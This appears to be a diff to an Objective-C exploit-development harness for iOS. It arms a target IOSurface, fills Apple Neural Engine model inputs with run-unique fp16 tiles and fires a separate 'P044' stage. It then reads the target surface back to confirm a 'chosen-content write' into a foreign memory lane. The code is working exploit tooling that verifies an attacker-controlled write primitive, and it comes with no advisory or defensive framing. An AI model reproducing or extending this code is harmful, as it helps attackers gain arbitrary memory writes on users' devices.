@@ -47,7 +47,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P186_BUILD @"p186-auto-aim-fire-v1"
+#define P186_BUILD @"p186-auto-aim-fire-v2-runfill"
 #define P186_SWEEP_MAX 4096
 
 typedef void *(*p186_create_t)(CFDictionaryRef);
@@ -186,6 +186,7 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
     L(@"");
     L(@"=== P3: AUTO-ARM ===");
     uint32_t target = 0;
+    uint16_t tile[4] = {0, 0, 0, 0};   /* this tap's run-unique fill (P3 fills) */
     for (int c = 0; c < nCands; c++) {
         if (cands[c].stable) { target = cands[c].sid; break; }
     }
@@ -208,15 +209,27 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
             writeToFile:m atomically:YES encoding:NSUTF8StringEncoding error:NULL];
         [@"127"
             writeToFile:r atomically:YES encoding:NSUTF8StringEncoding error:NULL];
+        /* v2 RUN-UNIQUE FILL: four distinct FINITE fp16 tiles, new every tap
+           (exponent 15 => 1.0..2.0, never NaN/Inf/zero -- the p187 fp16 law:
+           finite values round-trip byte-exact through the ANE). A target that
+           changes must now carry THIS tap's tiles to count as our write. */
+        int nTile = 0;
+        while (nTile < 4) {
+            uint16_t v = (uint16_t)(0x3C00u | (arc4random() & 0x03FFu));
+            int dup = 0;
+            for (int k = 0; k < nTile; k++) if (tile[k] == v) dup = 1;
+            if (!dup) tile[nTile++] = v;
+        }
         NSMutableString *zebra = [NSMutableString string];
         for (int i = 0; i < 127; i++)
-            [zebra appendFormat:@"%@%@", (i ? @"," : @""),
-             (i & 1) ? @"0000" : @"ffff"];
+            [zebra appendFormat:@"%@%04x", (i ? @"," : @""), tile[i & 3]];
         [zebra writeToFile:f atomically:YES encoding:NSUTF8StringEncoding error:NULL];
         L([NSString stringWithFormat:
-           @"[P3] TARGET ARMED: p044_target.txt=%u (stable, 16KB, marker-free)",
-           target]);
-        L(@"[P3] model=XVRC27_127in_copyout req_in=127 fill=127-tile zebra");
+            @"[P3] TARGET ARMED: p044_target.txt=%u (stable, 16KB, marker-free)",
+            target]);
+        L([NSString stringWithFormat:
+            @"[P3] model=XVRC27_127in_copyout req_in=127 fill=RUN-UNIQUE %04x,%04x,%04x,%04x",
+            tile[0], tile[1], tile[2], tile[3]]);
         L(@"[P3] invoking the P044 fire NOW (its v57/v64 gates re-validate)...");
     }
 
@@ -230,11 +243,57 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
     L(@"");
     L(@"=== P5: COMPOSITE VERDICT ===");
     L([NSString stringWithFormat:
-       @"[p186] target=%u stable=%d -- the P044 verdict rows above decide "
-       @"(v64 RESOLVES + the foreign-lane diff + pred status). "
-       @"A foreign-lane diff>0 = the note-164 class write receipt. "
-       @"NEVER hasKread.",
-       target, 1]);
+        @"[p186] target=%u stable=%d -- the structure match below decides. "
+        @"NEVER hasKread.",
+        target, 1]);
+
+    /* v2 STRUCTURE MATCH (the note-164 proof, computed in-app): the copyout
+       model writes out[i] = input_(i %% 127)'s tile, i.e. expected fp16
+       element i = tile[(i %% 127) %% 4], LE, 256 elements = 512 bytes. A
+       target that merely CHANGED is not a receipt; only this tap's tiles in
+       this order are. */
+    {
+        IOSurfaceRef f = sfLookup(target);
+        if (!f) {
+            L([NSString stringWithFormat:
+                @"[P5] sid=%u no longer resolves after the fire -- no match check",
+                target]);
+        } else {
+            uint16_t got[256];
+            int locked = 0, matched = 0;
+            memset(got, 0, sizeof got);
+            if (sfLock && sfBase) {
+                if (sfLock(f, 1, NULL) == 0) {
+                    memcpy(got, sfBase(f), sizeof got);
+                    sfLock(f, 0, NULL);
+                    locked = 1;
+                }
+            }
+            CFRelease(f);
+            if (!locked) {
+                L(@"[P5] target lock failed -- no match check");
+            } else {
+                for (int i = 0; i < 256; i++)
+                    if (got[i] == tile[i % 127 % 4]) matched++;
+                NSMutableString *w = [NSMutableString string];
+                for (int i = 0; i < 8; i++)
+                    [w appendFormat:@"%@%04x", (i ? @" " : @""), got[i]];
+                L([NSString stringWithFormat:
+                    @"[P5] post-fire first 8 fp16: %@", w]);
+                L([NSString stringWithFormat:
+                    @"[P5] STRUCTURE MATCH: %d/256 elements carry this tap's tiles "
+                    @"in copyout order", matched]);
+                if (matched == 256)
+                    L(@"[P5] *** CHOSEN-CONTENT WRITE: 256/256 -- the note-164 class "
+                        "receipt on this SKU ***");
+                else if (matched > 0)
+                    L(@"[P5] PARTIAL match -- inspect the word map before claiming");
+                else
+                    L(@"[P5] NO MATCH -- the target does not hold our content; any "
+                        "diff reported by P044 is not our chosen write");
+            }
+        }
+    }
 
     if (fd >= 0) { fcntl(fd, F_FULLFSYNC); close(fd); }
     return log;
